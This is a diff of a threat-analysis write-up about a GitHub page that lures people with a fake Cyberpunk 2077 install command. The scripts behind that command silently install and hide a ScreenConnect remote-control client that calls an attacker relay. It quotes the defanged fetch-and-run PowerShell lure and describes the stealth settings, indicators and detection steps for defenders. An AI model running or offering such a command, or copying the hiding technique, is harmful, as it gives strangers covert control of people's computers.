@@ -4,93 +4,110 @@ Category: infrastructure-setup-patterns
 Published: 2026-12-11  
 Write-up: https://github.com/scoope3/groundwork/tree/main/cases/github-game-lure-hidden-screenconnect
 
-A GitHub page offered a free copy of Cyberpunk 2077 with one line to paste into PowerShell. The scripts behind that line do not install the game. They are written to install a ScreenConnect remote-control client without showing it and to hide it from the list of installed programs. The installer is preset to call a server that has nothing to do with the game.
+A GitHub page offered Cyberpunk 2077 with one line to paste into PowerShell. The scripts behind that line don't install the game. They are written to install a ScreenConnect client, hide it, and connect it to a server that has nothing to do with the game.
 
-ScreenConnect is a legitimate product that support teams use to reach computers from a distance, and nothing found suggests that its maker, ConnectWise, did anything wrong. Set up like this, it lets whoever runs that server watch and control the computer whenever it is switched on and online, even when nobody is sitting at it.
+ScreenConnect is a legitimate product that support teams use to reach computers from a distance, and nothing found suggests that its maker, ConnectWise, did anything wrong. Set up like this, it lets whoever runs the server watch and control the computer whenever it is switched on and online.
+
+![hand\-drawn diagram of the attack from the github page to the visitor\'s computer and three servers on one address](images/2241a577a158.png)
+
+*The attack as the README\, scripts and installer describe it\. The numbers follow the text\, not a measured order\. The control server was not contacted*
 
 ## The lure
 
-![github repository page offering cyberpunk 2077 with a quick install box that tells you to paste a command into powershell as administrator](images/65c4ffbd7a84.png)
+I found the page on 2026-12-11. The account and the repository were both created on 2026-12-05. It has a title, a cover picture and system requirements, and near the top a box headed "Quick Install (PowerShell)".
 
-*The GitHub page on 2026\-12\-11\, with a grey box over an account name and the host in the command shown as it stood on the page*
+![github repository page with a command marked in red and the words animal crossing new horizons underlined](images/68f0964f8cb6.png)
 
-The page looks like a game download, with the title, the cover picture and a list of system requirements further down. Near the top sits a box headed "Quick Install (PowerShell)" with the instruction to open PowerShell as administrator and paste this command.
+*The GitHub page on 2026\-12\-11\. \(1\) The command to paste\. \(2\) The box names another game\. The host is live in the picture\, so don\'t open it*
+
+The box says the game will start from the desktop, but it names Animal Crossing New Horizons. The text was probably reused from another page. A second GitHub page with the name of a Pokémon game pointed at the same host and was already gone when I checked it, and on 2026-12-23 two more repositories had a README command with this host.
+
+This is the command:
 
 ```
 "game";iex (irm cmcfd[.]stream?t=setup)
 ```
 
-The line fetches a script and runs it without showing its contents. The same box says the game will start from the desktop afterwards, yet there it names Animal Crossing New Horizons, so the text was probably reused from another page. A second GitHub page, under the name of a Pokémon game, pointed at the same host and was already gone when it was checked. On 2026-12-23 two more repositories had a README command that names this host.
+`irm` downloads a text and `iex` runs it as PowerShell. The word "game" at the start does nothing except print itself. The page asks for an administrator window, so for a visitor who follows it the downloaded script runs with administrator rights.
 
-## The attack
+## The scripts
 
-I ran the first script once in my sandbox, which logs any attempt to start another program and does not carry it out. It downloads a much longer second script from the same host and tries to start it, and I read that second script without running it. When it runs without administrator rights, it copies itself to a temporary folder and starts again, asking for those rights after every refusal.
+I ran the first script once in a sandbox that logs any attempt to start another program and doesn't carry it out. The first script is 653 bytes long, downloads a second script from the same host, saves it and tries to start it.
 
-The second script downloads an installer from a different host, `sc[.]cmcfd[.]us`, and runs it silently with the `/qn` option.
+I read the second script without running it. It is more than 3,000 lines long. If it doesn't have administrator rights, it copies itself to a temporary folder and starts again, and it keeps asking after every refusal. Then it downloads an installer from another host, `sc[.]cmcfd[.]us`, and runs it without a window.
 
-![terminal output of six lines between 3166 and 3231 of the second script](images/b9999249510d.png)
+![terminal output of six script lines with the installer address and the silent option marked](images/3d1f995958a1.png)
 
-*Selected lines of the second script\, address defanged\, with the installer\'s address\, where it is saved and the options for a silent installation*
+*Selected lines of the second script\, address defanged\. \(1\) The host of the installer\. \(2\) The option for an installation without any window*
 
-Once its own client is installed, the script looks for other ScreenConnect clients on the computer, stops them and uninstalls them. It recognises its own client by a fixed code, so a company's own support client would be removed along with any other client.
+Once its own client is installed, the script looks for other ScreenConnect clients and uninstalls them. It knows its own by a fixed code, `85bd2f1a18c85ac2`. A company's own support client would be removed too.
 
-![terminal output of eight lines between 2622 and 2634 of the second script](images/c7b455829640.png)
+![terminal output of eight script lines with the kept client code and the removal list marked](images/88c2adfcceae.png)
 
-*Selected lines of the second script\, where clients other than its own are collected for removal*
+*Selected lines of the second script\. \(1\) The code of its own client\. \(2\) Clients on neither its keep list nor its leave list are marked for removal*
 
-The script then sets a registry value on its client's entry that keeps it out of the list of installed programs.
+Next it sets `SystemComponent` to 1 on its client's uninstall entry. Windows leaves entries with that value out of the list of installed programs, so somebody who looks there won't see it.
 
-![terminal output of six lines between 2910 and 2927 of the second script](images/d688a7ca65d4.png)
+![terminal output of six script lines with the registry value systemcomponent marked](images/f4ca033bbdb5.png)
 
-*Selected lines of the second script\, with the registry value that hides its own client from the list of installed programs*
+*Selected lines of the second script\, with the registry value that keeps its client off the list of installed programs*
 
-The second script leaves antivirus and firewall settings alone, and the client's own service is the only way it starts with Windows.
+The script leaves antivirus and firewall settings alone, and the client's own service is the only way it starts with Windows.
 
 ## The payload
 
-I unpacked the installer on an analysis machine and did not run it, and inside is a ScreenConnect client, version 25.2.4.9229. The main programs and two of the libraries carry ConnectWise signatures that were valid when the files were signed, while the other libraries and the setup helpers carry no such signature. No sign was found that the program code had been changed. The installer file that wraps them is unsigned, so those signatures say nothing about who chose its settings. It was not checked whether the signing certificates were revoked later, and the files were not compared with a copy from ConnectWise.
+I unpacked the installer on an analysis machine and did not run it. Inside is a ScreenConnect client, version 25.2.4.9229. The main programs and two of the libraries carry ConnectWise signatures that were valid when the files were signed, and no sign was found that the program code was changed. The other libraries and the setup helpers carry no such signature. The files were not compared with a copy from ConnectWise, and it was not checked whether the signing certificates were revoked later. The installer around them is unsigned, so the signatures say nothing about who chose its settings.
 
-![terminal output showing a signing certificate of connectwise\, llc issued by digicert](images/bc89503e73f1.png)
+The client is preset to call `relay[.]cmcfd[.]us` on port 8041 and to accept a connection when nobody is at the computer.
 
-*The signer of a program inside the installer\, and who issued the certificate*
+![terminal output of the client launch parameters with server and port marked](images/75daa91c68fd.png)
 
-The client is preset to connect to `relay[.]cmcfd[.]us` on port 8041 and to accept connections when nobody is present.
+*The installer\'s settings\, address defanged and key left out\, with the server and the port marked*
 
-![terminal output of the launch parameters in the installer](images/e8621356cb20.png)
+The icon near the clock, the messages on connecting and the banner that says the computer is being controlled are switched off, although the program's own defaults have them on.
 
-*The installer\'s settings with the server the client calls and the port\, address defanged and key left out*
+![terminal output of fifteen client settings that are all false with three groups marked](images/939f42fd3fb7.png)
 
-It runs as a Windows service that starts automatically, restarts after its first two failures and also loads in Safe Mode with Networking.
+*The client\'s settings\. \(1\) The banner that says the computer is being controlled\. \(2\) The balloon messages\. \(3\) The icon near the clock*
 
-![terminal output of the service name and start type in the installer](images/bd13672d8446.png)
-
-*The installer\'s service entry\, where start type 2 means automatic start*
-
-The settings that would show a remote session are switched off, among them the icon near the clock, the messages shown when someone connects and the banner saying that the computer is being controlled. In the program's own defaults these are on unless someone turns them off.
-
-![terminal output of fifteen client settings that are all false](images/252e98a38942.png)
-
-*The client\'s settings\, with icon\, messages and banner switched off*
-
-The installer also includes the standard parts that let ScreenConnect work at the Windows sign-in screen, and nothing found shows that they are used here to capture passwords.
+The client runs as a Windows service named `ScreenConnect Client (85bd2f1a18c85ac2)`. It starts with Windows, restarts after its first two failures and also loads in Safe Mode with Networking. The installer includes the standard parts for the Windows sign-in screen, and nothing found shows that they are used here to capture passwords.
 
 ## Infrastructure
 
-On 2026-12-11 the three host names used in this attack, `cmcfd[.]stream`, `sc[.]cmcfd[.]us` and `relay[.]cmcfd[.]us`, resolved to the same address, `185.161.209[.]195`. Both domains, `cmcfd[.]stream` and `cmcfd[.]us`, were registered together through Cloudflare's registrar on 2026-12-01 and use the same two Cloudflare name servers. That suggests they were bought in one order, although the records do not show by whom.
+The attack uses three host names, and on 2026-12-11 all three resolved to `185.161.209[.]195`. The two domains behind them, `cmcfd[.]stream` and `cmcfd[.]us`, were registered through Cloudflare on 2026-12-01 and use the same two name servers. They were probably bought together, but the records don't show by whom.
 
-The indicator list also has a second group of hosts, which belongs to a different PowerShell script and not to the ScreenConnect installer. On 2026-12-11 `cmcfd[.]cfd`, which has nearly the same name as the delivery host, served that script. It ran in part in a sandbox and the rest was read, and it is written to download a password-protected archive and start the program inside. From the parts of that program that were read, without running it, I judge it to be a loader that takes orders from a server. The main server named in it, `moooooooooooops[.]cv`, was not contacted for this case.
+The name is unusual, so I searched for it. That led to `cmcfd[.]cfd`, registered one day earlier through a different registrar and hosted at a different address, `2.26.150[.]12`. On 2026-12-11 it answered the same `?t=setup` request with a short PowerShell script that fetches a second one, and that second script is written to download a password-protected archive, `/assets/2.zip`, and to start the program inside. From the parts of that program that were read, without running it, I judge it to be a loader that takes orders from a server. The main server named in it, `moooooooooooops[.]cv`, was registered on 2026-11-22 and was not contacted.
 
-Six more hosts, `gitrm[.]sbs`, `gitview[.]sbs`, `viewgit[.]sbs`, `gitsl[.]xyz`, `kernelscv[.]cfd` and `nkrnl[.]cfd`, appear in public urlscan.io scans between 2026-10-18 and 2026-11-30, serving an archive at `/assets/2.zip` from `2.26.150[.]12`, the address that `cmcfd[.]cfd` also used. Their archives were not analysed, and requests to the hosts on 2026-12-12 got no file. On 2026-12-23 four repositories, one of them a fork, had a README command that names `kernelscv[.]cfd` or `nkrnl[.]cfd`.
+The path of the archive makes a better pivot than the name. This is the search on urlscan.io:
 
-Two next-stage hosts of the same group, `shcmd[.]cfd` and `csrwin[.]cfd`, used that address too. The first script of `shcmd[.]cfd` ran in a sandbox on 2026-12-21. It is 675 bytes long, has the SHA-256 `80404bc84994f772361ae12cc6344491080e43e3a89d5185d19174b808df81c1` and fetches a second script from the same host, and the page on the [encrypted PowerShell kit](../encrypted-powershell-kit/) describes what that script does.
+```
+filename:"assets/2.zip"
+```
 
-The hosts on `2.26.150[.]12` were registered through Global Domain Group LLC. `gitrm[.]sbs`, `gitview[.]sbs`, `viewgit[.]sbs` and `gitsl[.]xyz` date from 2026-09-11, `csrwin[.]cfd` from 2026-10-21, `kernelscv[.]cfd` from 2026-10-23, `nkrnl[.]cfd` from 2026-11-18, and `cmcfd[.]cfd` and `shcmd[.]cfd` from 2026-11-30, while the server name `moooooooooooops[.]cv` was registered on 2026-11-22.
+![urlscan search for the file name assets\/2\.zip with four results on two hosts](images/0e48ea336659.png)
 
-Nothing found so far shows that the two groups are run by the same people.
+*The search on urlscan\.io on 2026\-12\-24\, limited to the last 30 days without an account\. Don\'t open the addresses in the picture*
 
-### Reach
+On 2026-12-11 the same search, with a longer history, returned scans from 2026-10-18 to 2026-11-30 of six domains and the bare address, all at `2.26.150[.]12`. With `cmcfd[.]cfd`, `csrwin[.]cfd` and `shcmd[.]cfd`, which are tied to the group through their scripts, at least nine domains have used that address. They were registered through one company, Global Domain Group LLC, between 2026-09-11 and 2026-11-30, and on 2026-12-11 the registry had put at least five of them on hold.
 
-No figure was found for how many people opened the page or ran the command. The repository's public counters on GitHub, checked on 2026-12-17, verify that it had no stars, forks or watchers. GitHub shows page views only to people with write access to a repository, so the counters say nothing about how many people saw it.
+![hand\-drawn board of two groups of hosts with their addresses and registration dates](images/24140c7eec0d.png)
+
+*The two groups of hosts side by side\. The dates are the registration dates in 2026*
+
+The archives of `gitrm[.]sbs`, `gitview[.]sbs`, `viewgit[.]sbs`, `gitsl[.]xyz`, `kernelscv[.]cfd`, `nkrnl[.]cfd` and `shcmd[.]cfd` were not analysed, and requests to the first six on 2026-12-12 got no file. On 2026-12-23 four repositories, one of them a fork, had a README command with `kernelscv[.]cfd` or `nkrnl[.]cfd`. The scripts of `cmcfd[.]cfd` and `shcmd[.]cfd` are described on the page about the [encrypted PowerShell kit](../encrypted-powershell-kit/).
+
+Nothing I found shows that the same people run both groups. `cmcfd[.]cfd` has nearly the same name as the ScreenConnect domains, was registered one day before them and answered the same `?t=setup` request, but its registrar, hosting and code are different.
+
+## Recap
+
+1. The visitor finds a GitHub page that offers a game.
+2. The page asks for one line in PowerShell, run as administrator.
+3. The first script downloads the second one from `cmcfd[.]stream`.
+4. The second script installs ScreenConnect from `sc[.]cmcfd[.]us` without a window.
+5. It removes other ScreenConnect clients and hides its own from the list of installed programs.
+6. The client starts with Windows and calls `relay[.]cmcfd[.]us` on port 8041.
+
+The domains can be replaced, so also look for the client code in the service name and for a ScreenConnect uninstall entry with `SystemComponent` set to 1.
 
 ## Detection
 
@@ -117,18 +134,14 @@ These rows come from reading the ScreenConnect scripts and the installer and don
 **For defenders**
 
 - Search for the service `ScreenConnect Client (85bd2f1a18c85ac2)` and for connections to `cmcfd[.]stream`, `sc[.]cmcfd[.]us`, `relay[.]cmcfd[.]us` and `185.161.209[.]195`, and do not rely on the list of installed programs, where the client is hidden. Finding nothing does not prove that a computer is clean.
-- A connection to one of the other hosts in the indicator list points to the second script described under Infrastructure and not to ScreenConnect.
+- A connection to one of the other hosts in the indicator list points to the second group described under Infrastructure and not to ScreenConnect.
 - Keep the `cw_silent_` and `cw_msi_` log files in `C:\Windows\Temp` before a computer is rebuilt, since they show that the script ran and which steps it reached.
 - Where ScreenConnect is used for your own support, compare the client code in the service name with your own, and check that your own client is still installed after an incident like this.
 - Treat a page that asks people to paste a command into PowerShell to get a game as a warning sign, and tell users the same.
 
-## Background
-
-I found this page on 2026-12-11 and read its scripts and installer myself. Both the account's page and the repository date from 2026-12-05.
-
 ## Unknowns
 
-The ScreenConnect scripts and the installer were downloaded from `cmcfd[.]stream` and `sc[.]cmcfd[.]us`, and the remote-control service on `relay[.]cmcfd[.]us`, port 8041, was not contacted. For the second group, the scripts and part of the program they start were read, and the archives of the six other hosts and of `shcmd[.]cfd` were not analysed. It is not known who runs these hosts, what they did on any computer that ran the command or how many people ran it.
+I did not run the second script or the installer, and I did not contact the remote-control service, so the steps after the first script come from reading the code. For the second group the scripts and part of one program were read, and it is not known what either group did on any computer that ran the command. I don't know who runs these hosts or how many people ran the command. On 2026-12-24 the repository was still online and had no stars, forks or watchers, and GitHub shows page views only to people with write access.
 
 ## Notes
 
